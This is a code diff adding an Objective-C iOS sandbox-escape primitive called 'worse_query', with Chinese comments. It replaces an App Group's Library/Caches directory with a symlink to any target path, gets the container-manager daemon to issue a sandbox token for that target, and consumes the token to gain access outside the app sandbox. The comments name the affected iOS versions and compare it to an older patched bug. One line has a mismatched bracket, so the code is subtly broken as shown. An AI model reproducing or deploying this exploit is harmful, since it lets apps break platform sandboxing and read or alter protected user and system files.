@@ -2643,3 +2643,114 @@ const char *ls_container_paths(void)
     if (count == 0) return NULL;
     return strdup(out.UTF8String);
 }
+
+// ===========================================================================
+//  Step188：worse_query 原始原语（forcequitOS/worse_query, GPL-3.0）
+//  和我们原来的 bad_query 是两代不同的 bug：
+//    bad_query  ：class 13 + part_domain "../../../.." 穿越（21 年那代，已被校验掉）
+//    worse_query：class 7(App Group) + part 3(Library/Caches) + 把自己组容器的
+//                 Library/Caches 换成指向目标的软链接，daemon 解析软链后签发目标 token。
+//  官方 README 明确：只需要任意 App Group（我们有 5 个），iOS 26.0–27.2 都有效。
+// ===========================================================================
+static NSString *WQPrimaryAppGroup(void)
+{
+    static NSString *cached = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        void *sec = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_NOW);
+        if (!sec) return;
+        typedef CFTypeRef (*CreateFn)(CFAllocatorRef);
+        typedef CFTypeRef (*CopyFn)(CFTypeRef, CFStringRef, CFErrorRef *);
+        CreateFn create = (CreateFn)dlsym(sec, "SecTaskCreateFromSelf");
+        CopyFn copyEnt = (CopyFn)dlsym(sec, "SecTaskCopyValueForEntitlement");
+        if (!create || !copyEnt) return;
+        CFTypeRef task = create(NULL);
+        if (!task) return;
+        CFTypeRef groups = copyEnt(task, CFSTR("com.apple.security.application-groups"), NULL);
+        if (!groups) return;
+        NSArray *arr = (__bridge_transfer NSArray *)groups;
+        NSFileManager *files = [NSFileManager defaultManager];
+        for (id item in arr) {
+            if (![item isKindOfClass:[NSString class]]) continue;
+            NSString *g = (NSString *)item;
+            NSURL *root = [files containerURLForSecurityApplicationGroupIdentifier:g];
+            if (root) { cached = [g copy]; sbx_log(@"worse_query: app group %@ -> %@", g, root.path); break; }
+        }
+    });
+    return cached;
+}
+
+int64_t wq_symlink_grant(NSString *target)
+{
+    if (target.length == 0) return -255;
+    struct stat st;
+    if (lstat(target.fileSystemRepresentation, &st) != 0) return -254;
+
+    NSString *group = WQPrimaryAppGroup();
+    if (!group) { sbx_log(@"worse_query: no app group available"); return -1; }
+
+    NSFileManager *files = [NSFileManager defaultManager];
+    NSURL *groupRoot = [files containerURLForSecurityApplicationGroupIdentifier:group];
+    if (!groupRoot) return -1;
+    NSString *caches = [[groupRoot URLByAppendingPathComponent:@"Library/Caches"] path);
+
+    void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
+    if (!mgr) return -2;
+    void *(*query_create)(void) = dlsym(mgr, "container_query_create");
+    void (*query_set_class)(void *, uint64_t) = dlsym(mgr, "container_query_set_class");
+    void (*query_set_group_identifiers)(void *, xpc_object_t) = dlsym(mgr, "container_query_set_group_identifiers");
+    void (*query_set_flags)(void *, uint64_t) = dlsym(mgr, "container_query_operation_set_flags");
+    void (*query_set_part)(void *, uint64_t) = dlsym(mgr, "container_query_operation_set_part");
+    void *(*query_get_single_result)(void *) = dlsym(mgr, "container_query_get_single_result");
+    void (*query_free)(void *) = dlsym(mgr, "container_query_free");
+    char *(*copy_sandbox_token)(void *) = dlsym(mgr, "container_copy_sandbox_token");
+    int64_t (*consume_extension)(const char *) = dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    if (!query_create || !query_set_class || !query_set_group_identifiers || !query_set_flags ||
+        !query_set_part || !query_get_single_result || !query_free || !copy_sandbox_token || !consume_extension) {
+        dlclose(mgr);
+        return -2;
+    }
+
+    void *query = query_create();
+    if (!query) { dlclose(mgr); return -3; }
+
+    NSOperatingSystemVersion osv = NSProcessInfo.processInfo.operatingSystemVersion;
+    BOOL altFlags = (osv.majorVersion == 26);   // 26.x 的 App Group 目标需要 1<<35
+    query_set_class(query, 7);
+    xpc_object_t identifier = xpc_string_create(group.UTF8String);
+    query_set_group_identifiers(query, identifier);
+    xpc_release(identifier);
+    query_set_part(query, 3);
+    query_set_flags(query, altFlags ? 0x0000000800000000ULL : 0x0000008000000000ULL);
+
+    [files removeItemAtPath:caches error:nil];
+    if (![files createSymbolicLinkAtPath:caches withDestinationPath:target error:nil]) {
+        [files createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:nil];
+        query_free(query);
+        dlclose(mgr);
+        return -4;
+    }
+
+    void *result = query_get_single_result(query);
+    if (!result) {
+        query_free(query);
+        dlclose(mgr);
+        [files removeItemAtPath:caches error:nil];
+        [files createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:nil];
+        return -5;
+    }
+    char *token = copy_sandbox_token(result);
+    if (!token) {
+        query_free(query);
+        dlclose(mgr);
+        return -6;
+    }
+    int64_t handle = consume_extension(token);
+    query_free(query);
+    free(token);
+    dlclose(mgr);
+    [files removeItemAtPath:caches error:nil];
+    [files createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:nil];
+    sbx_log(@"worse_query: grant %@ handle=%lld group=%@ alt=%d", target, handle, group, altFlags);
+    return handle;
+}
